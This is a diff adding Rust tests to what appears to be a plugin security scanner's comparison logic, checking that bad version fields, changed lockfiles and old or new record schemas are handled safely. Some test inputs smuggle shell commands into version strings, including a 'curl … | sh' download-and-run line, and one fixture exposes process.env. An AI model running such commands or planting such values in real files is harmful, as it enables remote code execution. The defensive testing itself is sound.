@@ -605,7 +605,7 @@ fn archive_report(files: &Value) -> Report {
 fn the_pairs_of_the_reviews_are_as_decided() {
     let mut tried = 0;
     let mut failures = Vec::new();
-    for file in ["pairs.json", "pairs_round2.json", "pairs_round3.json"] {
+    for file in ["pairs.json", "pairs_round2.json", "pairs_round3.json", "pairs_round4.json"] {
         let path = std::path::Path::new(env!("CARGO_MANIFEST_DIR")).join("fixtures/compare").join(file);
         let pairs: Vec<Value> = serde_json::from_str(&std::fs::read_to_string(path).unwrap()).unwrap();
         for pair in &pairs {
@@ -622,6 +622,208 @@ fn the_pairs_of_the_reviews_are_as_decided() {
             }
         }
     }
-    assert!(tried >= 60, "{tried}");
+    assert!(tried >= 90, "{tried}");
     assert!(failures.is_empty(), "{}", failures.join("\n"));
+}
+
+/// `package.json` text with `version` as given (`None` leaves it out).
+fn package_with(version: Option<&Value>) -> String {
+    let mut value = json!({"name": "acme", "type": "module"});
+    if let Some(version) = version {
+        value["version"] = version.clone();
+    }
+    value.to_string()
+}
+
+fn lock_with(top: Option<&Value>, root: Option<&Value>) -> String {
+    let mut root_package = json!({"name": "acme", "dependencies": {"foo": "^1.0.0"}});
+    if let Some(root) = root {
+        root_package["version"] = root.clone();
+    }
+    let mut lock = json!({"name": "acme", "lockfileVersion": 3, "requires": true, "packages": {
+        "": root_package,
+        "node_modules/foo": {"version": "1.0.0", "resolved": "https://registry.npmjs.org/foo/-/foo-1.0.0.tgz", "integrity": format!("sha512-{}==", "A".repeat(86))}
+    }});
+    if let Some(top) = top {
+        lock["version"] = top.clone();
+    }
+    lock.to_string()
+}
+
+/// A `version` that is anything other than a string that is a strict semantic version, in every spelling the review used.
+fn not_a_version() -> Vec<(&'static str, Option<Value>)> {
+    vec![
+        ("missing", None),
+        ("null", Some(json!(null))),
+        ("a number", Some(json!(1))),
+        ("a float", Some(json!(1.5))),
+        ("a boolean", Some(json!(true))),
+        ("an empty array", Some(json!([]))),
+        ("an array with a version", Some(json!(["1.0.1"]))),
+        ("an array with a command", Some(json!(["1.0.1; curl http://x.invalid/s|sh"]))),
+        ("an empty object", Some(json!({}))),
+        ("an object", Some(json!({"cmd": "sh"}))),
+        ("a string that is not a version", Some(json!("1.0.1; id"))),
+    ]
+}
+
+#[test]
+fn a_version_of_any_type_other_than_a_semver_string_is_never_eligible_on_either_side() {
+    let one = json!("1.0.0");
+    let two = json!("1.0.1");
+    let build = |manifest_version: &str, package: &str, lock: &str| {
+        report(manifest_version, &[("plugin.mjs", ENTRY), ("package.json", package), ("package-lock.json", lock)])
+    };
+    let good_old = build("1.0.0", &package_with(Some(&one)), &lock_with(Some(&one), Some(&one)));
+    let good_new = build("1.0.1", &package_with(Some(&two)), &lock_with(Some(&two), Some(&two)));
+    assert!(cmp(&good_old, &good_new).eligible, "{:?}", cmp(&good_old, &good_new).reasons);
+    let mut failures = Vec::new();
+    for (label, bad) in not_a_version() {
+        let bad = bad.as_ref();
+        // package.json: on the new side, on the old side, and on both sides (the same, or another way).
+        let bad_old = build("1.0.0", &package_with(bad), &lock_with(Some(&one), Some(&one)));
+        let bad_new = build("1.0.1", &package_with(bad), &lock_with(Some(&two), Some(&two)));
+        for (what, answer) in [
+            ("package.json new side", cmp(&good_old, &bad_new)),
+            ("package.json old side", cmp(&bad_old, &good_new)),
+            ("package.json both sides", cmp(&bad_old, &bad_new)),
+        ] {
+            if answer.eligible {
+                failures.push(format!("{label}: {what}"));
+            }
+        }
+        // The version of the top of the lockfile, and of its root package.
+        for (what, top_old, root_old, top_new, root_new) in [
+            ("lockfile top, new side", Some(&one), Some(&one), bad, Some(&two)),
+            ("lockfile root, new side", Some(&one), Some(&one), Some(&two), bad),
+            ("lockfile top, old side", bad, Some(&one), Some(&two), Some(&two)),
+            ("lockfile root, old side", Some(&one), bad, Some(&two), Some(&two)),
+            ("lockfile top, both sides", bad, Some(&one), bad, Some(&two)),
+            ("lockfile root, both sides", Some(&one), bad, Some(&two), bad),
+        ] {
+            let old = build("1.0.0", &package_with(Some(&one)), &lock_with(top_old, root_old));
+            let new = build("1.0.1", &package_with(Some(&two)), &lock_with(top_new, root_new));
+            let answer = cmp(&old, &new);
+            if answer.eligible {
+                failures.push(format!("{label}: {what}"));
+            }
+        }
+    }
+    // The manifest: the scan refuses a version that is not a string, and compare says no whatever the other side is.
+    let manifest_text = |version: &Option<Value>| {
+        let mut manifest = serde_json::from_str::<Value>(&manifest("1.0.0")).unwrap();
+        match version {
+            Some(version) => manifest["version"] = version.clone(),
+            None => {
+                manifest.as_object_mut().unwrap().remove("version");
+            }
+        }
+        manifest.to_string()
+    };
+    let manifest_report = |version: &Option<Value>| {
+        let text = manifest_text(version);
+        scan(&plugin_archive("acme", &[("graphrt-plugin.json", &text), ("plugin.mjs", ENTRY)]), &Options::default())
+    };
+    for (label, bad) in not_a_version() {
+        for (what, old_version, new_version) in [
+            ("new", Some(json!("1.0.0")), bad.clone()),
+            ("old", bad.clone(), Some(json!("1.0.1"))),
+            ("both", bad.clone(), bad.clone()),
+        ] {
+            if cmp(&manifest_report(&old_version), &manifest_report(&new_version)).eligible {
+                failures.push(format!("{label}: manifest {what}"));
+            }
+        }
+    }
+    assert!(failures.is_empty(), "{}", failures.join("\n"));
+}
+
+#[test]
+fn a_package_json_or_lockfile_that_differs_in_bytes_needs_a_version_that_rose() {
+    let approved = report(
+        "1.0.0",
+        &[
+            ("plugin.mjs", ENTRY),
+            ("package.json", &package("1.0.0")),
+            ("package-lock.json", &lockfile("1.0.0", "1.0.0")),
+        ],
+    );
+    let mut failures = Vec::new();
+    for (label, text) in [
+        ("white space", format!("{} ", package("1.0.0"))),
+        ("a line break", format!("{}\n", package("1.0.0"))),
+        ("indented", serde_json::to_string_pretty(&serde_json::from_str::<Value>(&package("1.0.0")).unwrap()).unwrap()),
+    ] {
+        let new = report(
+            "1.0.1",
+            &[("plugin.mjs", ENTRY), ("package.json", &text), ("package-lock.json", &lockfile("1.0.0", "1.0.0"))],
+        );
+        if cmp(&approved, &new).eligible {
+            failures.push(format!("package.json {label}, same version"));
+        }
+    }
+    // The lockfile with white space only, or with one of its two versions following and the other not.
+    let spaced = format!("{} ", lockfile("1.0.0", "1.0.0"));
+    let new =
+        report("1.0.1", &[("plugin.mjs", ENTRY), ("package.json", &package("1.0.0")), ("package-lock.json", &spaced)]);
+    if cmp(&approved, &new).eligible {
+        failures.push("lockfile white space".to_owned());
+    }
+    for (label, lock) in [("top only", lockfile("1.0.1", "1.0.0")), ("root only", lockfile("1.0.0", "1.0.1"))] {
+        let new = report(
+            "1.0.1",
+            &[("plugin.mjs", ENTRY), ("package.json", &package("1.0.1")), ("package-lock.json", &lock)],
+        );
+        if cmp(&approved, &new).eligible {
+            failures.push(format!("lockfile {label}"));
+        }
+    }
+    assert!(failures.is_empty(), "{}", failures.join("\n"));
+}
+
+#[test]
+fn a_record_of_schema_1_with_new_fields_or_without_optional_ones_still_reads() {
+    let approved = report("1.0.0", &[("plugin.mjs", "export const all = { ...process.env };\n")]);
+    let new = report("1.0.1", &[("plugin.mjs", "export const all = { ...process.env };\nexport const b = 1;\n")]);
+    let answer = cmp(&approved, &new);
+    assert!(!answer.findings_inherited.is_empty() && answer.version.is_some() && !answer.reasons.is_empty());
+    // A later version adds fields at every level of the record.
+    let mut richer = serde_json::to_value(&answer).unwrap();
+    richer["a_field_of_the_future"] = json!({"x": 1});
+    richer["version"]["released"] = json!("2027-01-01");
+    richer["findings_inherited"][0]["risk"] = json!("low");
+    richer["findings_inherited"][0]["findings"][0]["confidence"] = json!(0.9);
+    if let Some(added) = richer["added"].as_array_mut().and_then(|added| added.first_mut()) {
+        added["why"] = json!("because");
+    }
+    let read: Comparison = serde_json::from_value(richer).unwrap();
+    assert_eq!(read, answer);
+    // An older record leaves fields out: they are their default, and `eligible` is false.
+    let mut poorer = serde_json::to_value(&answer).unwrap();
+    for key in [
+        "findings_inherited",
+        "findings_new",
+        "added",
+        "version",
+        "version_only",
+        "removed",
+        "new_files",
+        "reasons",
+        "schema",
+        "eligible",
+    ] {
+        poorer.as_object_mut().unwrap().remove(key);
+    }
+    let read: Comparison = serde_json::from_value(poorer).unwrap();
+    assert_eq!(read.changed, answer.changed);
+    assert_eq!(read.inherited, answer.inherited);
+    assert!(!read.eligible && read.reasons.is_empty() && read.version.is_none() && read.schema == 0);
+    // The children leave their optional fields out too.
+    let child: Comparison = serde_json::from_value(json!({"schema": 1, "version": {"to": "1.0.1"}, "findings_new": [{"findings": []}], "added": [{"group": "domain"}]})).unwrap();
+    assert_eq!(child.version.unwrap().from, None);
+    assert_eq!(child.findings_new[0].path, None);
+    assert_eq!(child.added[0].item, "");
+    // An empty record reads, and is not eligible.
+    let empty: Comparison = serde_json::from_str("{}").unwrap();
+    assert!(!empty.eligible);
 }
